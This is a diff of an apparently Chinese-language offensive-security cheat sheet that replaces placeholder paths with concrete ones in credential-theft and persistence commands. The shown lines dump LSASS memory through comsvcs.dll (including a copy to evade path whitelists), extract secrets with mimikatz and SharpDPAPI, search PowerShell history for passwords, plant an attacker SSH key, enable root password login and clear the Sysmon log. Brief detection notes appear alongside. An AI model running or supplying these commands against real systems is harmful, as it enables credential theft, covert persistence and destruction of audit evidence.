@@ -48,8 +48,8 @@ powershell -c "Get-Process lsass | Select-Object Id,ProcessName"
 rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 672 C:\Windows\Temp\lsass.dmp full
 
 # 变体：拷贝 dll 到可写目录再调用（绕某些白名单路径规则）
-copy C:\Windows\System32\comsvcs.dll C:\Users\<USER>\comsvcs.dll
-rundll32.exe C:\Users\<USER>\comsvcs.dll, MiniDump 672 C:\Users\<USER>\lsass.dmp full
+copy C:\Windows\System32\comsvcs.dll C:\Users\Public\comsvcs.dll
+rundll32.exe C:\Users\Public\comsvcs.dll, MiniDump 672 C:\Users\Public\lsass.dmp full
 ```
 
 **前置**：本地管理员 + `SeDebugPrivilege`（管理员组默认持有，UAC 提权后可用）；lsass 未开 RunAsPPL。
@@ -65,7 +65,7 @@ mimikatz # sekurlsa::logonpasswords
 **清理**：
 ```powershell
 Remove-Item C:\Windows\Temp\lsass.dmp -Force
-Remove-Item C:\Users\<USER>\comsvcs.dll -Force
+Remove-Item C:\Users\Public\comsvcs.dll -Force
 wevtutil cl "Microsoft-Windows-Sysmon/Operational"   # 仅在无集中采集时才有意义
 ```
 
@@ -92,7 +92,7 @@ Get-ChildItem C:\Windows\Temp\*.dmp | Remove-Item -Force
 ```powershell
 # [目标] 图形操作：任务管理器 → 详细信息 → 选中 lsass.exe → 右键"创建转储文件"
 # 输出路径固定：
-C:\Users\<USER>\AppData\Local\Temp\lsass.DMP
+C:\Users\<用户名>\AppData\Local\Temp\lsass.DMP
 # 命令行等价（打开 GUI 后用键盘操作）：taskmgr.exe
 ```
 
@@ -245,7 +245,7 @@ SharpDPAPI.exe vaults /unprotect
 SharpDPAPI.exe rdg /unprotect
 SharpDPAPI.exe certificates /machine
 SharpDPAPI.exe machinemasterkeys /rpc
-SharpDPAPI.exe blob /target:C:\Users\<USER>\AppData\Local\Google\Chrome\User Data\Local State
+SharpDPAPI.exe blob /target:C:\Users\u\AppData\Local\Google\Chrome\User Data\Local State
 # mimikatz 等价
 mimikatz # dpapi::masterkey /in:"%APPDATA%\Microsoft\Protect\<SID>\<GUID>" /password:UserPass
 mimikatz # dpapi::cred /in:"%APPDATA%\Microsoft\Credentials\<GUID>"
@@ -440,7 +440,7 @@ python3 mobaxterm_decrypt.py -f MobaXterm.ini -p 'MasterPass'
 type "$env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt"
 Select-String -Path "$env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" -Pattern "pass|pwd|secret|token|key|credential"
 # 多用户 / 多主机
-Get-ChildItem C:\Users\<USER>\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\*.txt -Recurse | Select-String -Pattern "password|net use|psexec|Invoke-"
+Get-ChildItem C:\Users\*\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\*.txt -Recurse | Select-String -Pattern "password|net use|psexec|Invoke-"
 
 # 剪贴板残留（同会话）
 Get-Clipboard
@@ -1160,10 +1160,10 @@ ssh-keygen -y -f id_rsa > id_rsa.pub
 
 # 植入自己的公钥（持久化）
 ssh-keygen -t ed25519 -f ./k -N ""
-mkdir -p <WORKDIR>/.ssh && chmod 700 <WORKDIR>/.ssh
-echo "ssh-ed25519 AAAAC3Nza... attacker@kali" >> <WORKDIR>/.ssh/authorized_keys
-chmod 600 <WORKDIR>/.ssh/authorized_keys
-chown -R user:user <WORKDIR>/.ssh
+mkdir -p /home/user/.ssh && chmod 700 /home/user/.ssh
+echo "ssh-ed25519 AAAAC3Nza... attacker@kali" >> /home/user/.ssh/authorized_keys
+chmod 600 /home/user/.ssh/authorized_keys
+chown -R user:user /home/user/.ssh
 ssh -i ./k user@[TGT]
 
 # sshd 允许 root 密码登录（快速开门）
@@ -1177,7 +1177,7 @@ systemctl restart sshd
 **检测**：`/var/log/auth.log` 的 `Accepted publickey`（新指纹）+ `sshd` 会话；`auditd` 规则监控 `authorized_keys` 写入（`-w /home/*/.ssh/authorized_keys -p wa`）；`last`/`lastlog` 异常来源 IP；`/etc/passwd` 变更（新 UID 0 账户）。
 **清理**：
 ```bash
-sed -i '/attacker@kali/d' <WORKDIR>/.ssh/authorized_keys
+sed -i '/attacker@kali/d' /home/user/.ssh/authorized_keys
 userdel -r backdoor 2>/dev/null
 # 恢复 sshd 配置并重启前先确认不会断连
 ```
